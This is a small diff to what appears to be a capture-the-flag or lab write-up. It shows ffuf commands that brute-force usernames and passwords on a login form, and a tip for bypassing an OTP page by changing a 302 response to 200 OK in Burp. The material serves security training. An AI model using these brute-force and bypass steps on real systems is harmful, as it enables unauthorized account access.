@@ -55,7 +55,7 @@ ffuf -w /opt/useful/seclists/Usernames/xato-net-10-million-usernames.txt -u http
 ffuf -w ./sa.txt -u http://{{IP}}/login.php -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "username={{USERNAME}}&password=FUZZ" -fr "Invalid credentials."
 # OTP fuzzing is a red herring. 
 ```
+
 At OTP page force open /profile.php then use Burp to change *302 Found* => **200 OK**. 
 
 ---- 
-
